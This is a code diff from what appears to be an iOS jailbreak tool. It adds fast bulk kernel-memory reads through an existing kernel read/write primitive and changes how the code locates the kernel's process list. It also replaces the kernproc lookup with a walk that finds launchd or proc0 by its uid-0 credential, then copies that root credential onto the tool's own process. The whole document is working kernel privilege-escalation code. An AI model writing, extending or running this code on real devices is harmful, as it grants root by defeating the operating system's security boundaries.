@@ -102,6 +102,27 @@ static int JBRead8(uint64_t address, uint8_t *value, jb_log_block_t logger,
     return KRWStatusOK;
 }
 
+/* Reads inside an open bulk session: every read rides the acknowledged
+ * host_statistics64 cache, so a full probe plus list walk costs seconds
+ * instead of one sealed-read round trip per qword. */
+static int JBBulkRead64(uint64_t address, uint64_t *value)
+{
+    uint64_t raw = 0;
+    int status = krw_kreadbuf(address, &raw, sizeof(raw));
+    if (status != KRWStatusOK) return status;
+    *value = JBCanonicalize39(raw);
+    return KRWStatusOK;
+}
+
+static int JBBulkRead32(uint64_t address, uint32_t *value)
+{
+    uint32_t raw = 0;
+    int status = krw_kreadbuf(address, &raw, sizeof(raw));
+    if (status != KRWStatusOK) return status;
+    *value = raw;
+    return KRWStatusOK;
+}
+
 static int JBWrite32(uint64_t address, uint32_t value, jb_log_block_t logger,
                      NSString *label)
 {
@@ -134,11 +155,12 @@ static int JBWrite8(uint64_t address, uint8_t value, jb_log_block_t logger,
  * caller decides to patch; every step validates a back-pointer so a wrong
  * allproc address aborts long before any write. */
 static int JBFindSelfProc(uint64_t allproc, uint64_t *selfProc,
-                          jb_log_block_t logger)
+                          BOOL useBulk, jb_log_block_t logger)
 {
     const JBiOS27Offsets *o = &kJBiOS27Offsets;
     uint64_t first = 0;
-    int status = JBRead64(allproc, &first, logger, @"allproc.lh_first");
+    int status = useBulk ? JBBulkRead64(allproc, &first) :
+        JBRead64(allproc, &first, logger, @"allproc.lh_first");
     if (status != KRWStatusOK) return status;
     if (!JBIsKernelPointer(first)) {
         return JBFail(@"allproc head was not a kernel pointer");
@@ -147,8 +169,8 @@ static int JBFindSelfProc(uint64_t allproc, uint64_t *selfProc,
     /* kernproc (proc0) check: le_prev of the first element must point back
      * at the list head, and its PID must be 0. */
     uint64_t prev = 0;
-    status = JBRead64(first + o->proc_list_prev, &prev, logger,
-                      @"proc0.le_prev");
+    status = useBulk ? JBBulkRead64(first + o->proc_list_prev, &prev) :
+        JBRead64(first + o->proc_list_prev, &prev, logger, @"proc0.le_prev");
     if (status != KRWStatusOK) return status;
     if (prev != allproc) {
         return JBFail([NSString stringWithFormat:
@@ -156,7 +178,8 @@ static int JBFindSelfProc(uint64_t allproc, uint64_t *selfProc,
             allproc, prev]);
     }
     uint32_t pid0 = UINT32_MAX;
-    status = JBRead32(first + o->proc_pid, &pid0, logger, @"proc0.p_pid");
+    status = useBulk ? JBBulkRead32(first + o->proc_pid, &pid0) :
+        JBRead32(first + o->proc_pid, &pid0, logger, @"proc0.p_pid");
     if (status != KRWStatusOK) return status;
     if (pid0 != 0) {
         return JBFail([NSString stringWithFormat:
@@ -167,7 +190,8 @@ static int JBFindSelfProc(uint64_t allproc, uint64_t *selfProc,
     uint64_t cur = first;
     for (unsigned i = 0; i < 4096; i++) {
         uint32_t pid = UINT32_MAX;
-        status = JBRead32(cur + o->proc_pid, &pid, logger, @"proc.p_pid");
+        status = useBulk ? JBBulkRead32(cur + o->proc_pid, &pid) :
+            JBRead32(cur + o->proc_pid, &pid, logger, @"proc.p_pid");
         if (status != KRWStatusOK) return status;
         if (pid == want) {
             *selfProc = cur;
@@ -176,8 +200,9 @@ static int JBFindSelfProc(uint64_t allproc, uint64_t *selfProc,
             return KRWStatusOK;
         }
         uint64_t next = 0;
-        status = JBRead64(cur + o->proc_list_next, &next, logger,
-                          @"proc.le_next");
+        status = useBulk ? JBBulkRead64(cur + o->proc_list_next, &next) :
+            JBRead64(cur + o->proc_list_next, &next, logger,
+                     @"proc.le_next");
         if (status != KRWStatusOK) return status;
         if (!JBIsKernelPointer(next)) break;
         if (next == cur) break;
@@ -187,42 +212,41 @@ static int JBFindSelfProc(uint64_t allproc, uint64_t *selfProc,
         @"pid %u was not reachable from allproc", want]);
 }
 
-/* Checks one static allproc candidate (runtime address). Returns 1 when the
- * head validates: first element is a kernel pointer whose le_prev points
- * back at the head and whose pid is 0 (proc0). Never writes memory. */
+/* Checks one static allproc candidate (runtime address) with bulk reads.
+ * The head must be a kernel pointer whose le_prev points back at the head
+ * and whose first element carries a plausible pid. proc0 no longer has to
+ * be first: launchd takes the head while proc0 is unlinked. */
 static int JBAllProcCandidateMatches(uint64_t allproc, jb_log_block_t logger)
 {
     const JBiOS27Offsets *o = &kJBiOS27Offsets;
     uint64_t first = 0, prev = 0;
-    uint32_t pid0 = UINT32_MAX;
-    if (JBRead64(allproc, &first, logger, @"allproc.lh_first") != KRWStatusOK) {
-        return 0;
-    }
+    uint32_t pid = UINT32_MAX;
+    if (JBBulkRead64(allproc, &first) != KRWStatusOK) return 0;
     if (!JBIsKernelPointer(first)) return 0;
-    if (JBRead64(first + o->proc_list_prev, &prev, logger,
-                 @"proc0.le_prev") != KRWStatusOK) {
+    if (JBBulkRead64(first + o->proc_list_prev, &prev) != KRWStatusOK) {
         return 0;
     }
     if (prev != allproc) return 0;
-    if (JBRead32(first + o->proc_pid, &pid0, logger, @"proc0.p_pid") !=
-        KRWStatusOK) {
-        return 0;
-    }
-    return pid0 == 0;
+    if (JBBulkRead32(first + o->proc_pid, &pid) != KRWStatusOK) return 0;
+    if (pid > 99999) return 0;
+    JBLog(logger, @"JB ALLPROC head=0x%016llx firstpid=%u", first, pid);
+    return 1;
 }
 
 /* Finds the real allproc among the static candidates. A wrong claim fails
  * here (the 24B119 run showed head=0 for the wrong slot), so every
  * candidate is probed read-only and raw head values are logged for any
- * future static-rescan work. */
+ * future static-rescan work. Requires an open bulk session for speed; the
+ * caller falls back to sealed reads when no session is available. */
 static int JBResolveAllProc(uint64_t slide, uint64_t *allprocOut,
                             jb_log_block_t logger)
 {
     for (unsigned i = 0; i < JB_ALLPROC_CANDIDATE_COUNT; i++) {
         uint64_t candidate = kJBAllProcCandidates[i] + slide;
         uint64_t head = 0;
-        if (krw_kreadbuf(candidate, &head, sizeof(head)) == KRWStatusOK) {
-            head = JBCanonicalize39(head);
+        if (JBBulkRead64(candidate, &head) == KRWStatusOK) {
+            JBLog(logger, @"JB ALLPROC candidate %u static=0x%016llx head=0x%016llx",
+                i, kJBAllProcCandidates[i], head);
         }
         if (JBAllProcCandidateMatches(candidate, logger)) {
             *allprocOut = candidate;
@@ -236,61 +260,49 @@ static int JBResolveAllProc(uint64_t slide, uint64_t *allprocOut,
     return JBFail(@"no allproc candidate validated");
 }
 
-/* Checks one static kernproc candidate (runtime address): p_proc_ro must be
- * a kernel pointer and the kernel credential must carry uid 0. Never writes
- * memory. */
-static int JBKernProcCandidateMatches(uint64_t kernProc,
-                                      jb_log_block_t logger)
+/* Walks the (already validated) proc list with bulk reads and returns the
+ * first process that can serve as the root-credential source: launchd
+ * (pid 1) or proc0 (pid 0), whichever is still linked. A candidate is
+ * accepted only when proc_ro -> pr_task loops back to proc + struct size
+ * and its ucred reads uid 0. Never writes memory. */
+static int JBFindRootCredSource(uint64_t allproc, uint64_t *rootProcOut,
+                                jb_log_block_t logger)
 {
     const JBiOS27Offsets *o = &kJBiOS27Offsets;
-    uint64_t kernRO = 0, kernCred = 0, task = 0;
-    uint32_t uid = UINT32_MAX, pid = UINT32_MAX;
-    /* kernproc is proc0, so its own pid must read 0. */
-    if (JBRead32(kernProc + o->proc_pid, &pid, logger, @"kernproc.p_pid") !=
-        KRWStatusOK) {
-        return 0;
-    }
-    if (pid != 0) return 0;
-    if (JBRead64(kernProc + o->proc_proc_ro, &kernRO, logger,
-                 @"kernproc.p_proc_ro") != KRWStatusOK) {
-        return 0;
-    }
-    if (!JBIsKernelPointer(kernRO)) return 0;
-    if (JBRead64(kernRO + o->proc_ro_ucred, &kernCred, logger,
-                 @"kernproc.ro.ucred") != KRWStatusOK) {
-        return 0;
-    }
-    if (!JBIsKernelPointer(kernCred)) return 0;
-    /* Loop-pointer check: proc_ro.pr_task must equal proc + struct size,
-     * exactly like the user-proc validation in JBResolveObjects. */
-    if (JBRead64(kernRO + o->proc_ro_task, &task, logger,
-                 @"kernproc.ro.pr_task") != KRWStatusOK) {
-        return 0;
-    }
-    if (task != kernProc + o->proc_struct_size) return 0;
-    if (JBRead32(kernCred + o->ucred_uid, &uid, logger, @"kern.uid") !=
-        KRWStatusOK) {
-        return 0;
-    }
-    return uid == 0;
-}
-
-/* Finds the real kernproc among the static candidates, read-only. */
-static int JBResolveKernProc(uint64_t slide, uint64_t *kernProcOut,
-                             jb_log_block_t logger)
-{
-    for (unsigned i = 0; i < JB_KERNPROC_CANDIDATE_COUNT; i++) {
-        uint64_t candidate = kJBKernProcCandidates[i] + slide;
-        if (JBKernProcCandidateMatches(candidate, logger)) {
-            *kernProcOut = candidate;
-            JBLog(logger, @"JB KERNPROC candidate %u matched static=0x%016llx",
-                i, kJBKernProcCandidates[i]);
-            return KRWStatusOK;
+    uint64_t cur = 0;
+    int status = JBBulkRead64(allproc, &cur);
+    if (status != KRWStatusOK) return status;
+    for (unsigned i = 0; i < 4096; i++) {
+        uint32_t pid = UINT32_MAX;
+        status = JBBulkRead32(cur + o->proc_pid, &pid);
+        if (status != KRWStatusOK) return status;
+        if (pid <= 1) {
+            uint64_t ro = 0, task = 0, cred = 0;
+            uint32_t uid = UINT32_MAX;
+            if (JBBulkRead64(cur + o->proc_proc_ro, &ro) == KRWStatusOK &&
+                JBIsKernelPointer(ro) &&
+                JBBulkRead64(ro + o->proc_ro_task, &task) == KRWStatusOK &&
+                task == cur + o->proc_struct_size &&
+                JBBulkRead64(ro + o->proc_ro_ucred, &cred) == KRWStatusOK &&
+                JBIsKernelPointer(cred) &&
+                JBBulkRead32(cred + o->ucred_uid, &uid) == KRWStatusOK &&
+                uid == 0) {
+                *rootProcOut = cur;
+                JBLog(logger, @"JB ROOTSRC pid=%u proc=0x%016llx ro=0x%016llx cred=0x%016llx",
+                    pid, cur, ro, cred);
+                return KRWStatusOK;
+            }
+            JBLog(logger, @"JB ROOTSRC pid=%u candidate 0x%016llx did not validate",
+                pid, cur);
         }
-        JBLog(logger, @"JB KERNPROC candidate %u static=0x%016llx did not match",
-            i, kJBKernProcCandidates[i]);
+        uint64_t next = 0;
+        status = JBBulkRead64(cur + o->proc_list_next, &next);
+        if (status != KRWStatusOK) return status;
+        if (!JBIsKernelPointer(next)) break;
+        if (next == cur) break;
+        cur = next;
     }
-    return JBFail(@"no kernproc candidate validated");
+    return JBFail(@"no root-credential source found under allproc");
 }
 
 /* Validates the proc -> proc_ro -> task -> proc_ro loop and the task map
@@ -347,7 +359,8 @@ static int JBResolveObjects(uint64_t selfProc, uint64_t *selfProcRO,
     return KRWStatusOK;
 }
 
-/* Copies uid/gid fields from the kernel process's credential. MAC label
+/* Copies uid/gid fields from the root credential source found under
+ * allproc (launchd or proc0). MAC label
  * slot 0 is the jailbreak-server marker (see Dopamine jbdomain_root.c);
  * with no launchd hook installed, 0 is the neutral value and the remaining
  * label slots are left untouched. */
@@ -551,24 +564,34 @@ int jb_rootify_self(jb_log_block_t logger)
     JBLog(logger, @"JB PRE getuid=%d getpid=%d", (int)getuid(),
         (int)getpid());
 
-    int status = JBResolveAllProc(info.kernelSlide, &allproc, logger);
-    if (status != KRWStatusOK) return status;
+    int status = KRWStatusOK;
+    BOOL bulkSessionOpen = NO;
+    /* The proc-list probe and walk ride the acknowledged bulk cache: one
+     * sealed read per qword would take hours. The session is opened only
+     * around the read-only phase and torn down before any write. */
+    if (krw_kread_bulk_session_begin() == KRWStatusOK) {
+        bulkSessionOpen = YES;
+    } else {
+        JBLog(logger, @"JB BULK session unavailable, falling back to sealed reads");
+    }
 
-    status = JBResolveKernProc(info.kernelSlide, &kernProc, logger);
-    if (status != KRWStatusOK) return status;
-
-    uint64_t selfProc = 0, procRO = 0, task = 0, map = 0, pmap = 0;
-    status = JBFindSelfProc(allproc, &selfProc, logger);
-    if (status != KRWStatusOK) return status;
-
-    /* kernproc must resolve before it can be used as the credential anchor. */
-    uint64_t kernRO = 0;
-    status = JBRead64(kernProc + o->proc_proc_ro, &kernRO, logger,
-                      @"kernproc.p_proc_ro");
-    if (status != KRWStatusOK) return status;
-    if (!JBIsKernelPointer(kernRO)) return JBFail(@"kernproc ro was invalid");
-
-    status = JBResolveObjects(selfProc, &procRO, &task, &map, &pmap, logger);
+    status = JBResolveAllProc(info.kernelSlide, &allproc, logger);
+    if (status == KRWStatusOK) {
+        status = JBFindRootCredSource(allproc, &kernProc, logger);
+    }
+    if (status == KRWStatusOK) {
+        uint64_t selfProc = 0;
+        status = JBFindSelfProc(allproc, &selfProc, bulkSessionOpen, logger);
+        if (status == KRWStatusOK) {
+            uint64_t procRO = 0, task = 0, map = 0, pmap = 0;
+            status = JBResolveObjects(selfProc, &procRO, &task, &map, &pmap,
+                                      logger);
+        }
+    }
+    if (bulkSessionOpen) {
+        krw_kread_bulk_session_end();
+        bulkSessionOpen = NO;
+    }
     if (status != KRWStatusOK) return status;
 
     status = JBRootCredential(kernProc, procRO, logger);
